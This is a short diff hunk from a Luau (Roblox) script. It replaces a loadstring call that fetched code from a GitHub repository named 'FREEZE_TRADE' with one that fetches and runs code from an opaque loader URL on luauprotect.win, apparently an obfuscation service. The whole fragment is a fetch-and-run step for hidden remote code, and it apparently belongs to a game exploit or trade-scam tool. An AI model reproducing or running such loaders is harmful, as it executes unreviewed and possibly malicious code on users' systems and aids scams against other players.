@@ -347,7 +347,7 @@ task.spawn(function()
 end)
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/FREEZE_TRADE/refs/heads/main/.lua"))()
+    loadstring(game:HttpGet("https://luauprotect.win/files/v1/loaders/25789ebfba9346903f768b5cbc62b0866e95340d"))()
 
     task.wait(1)
 
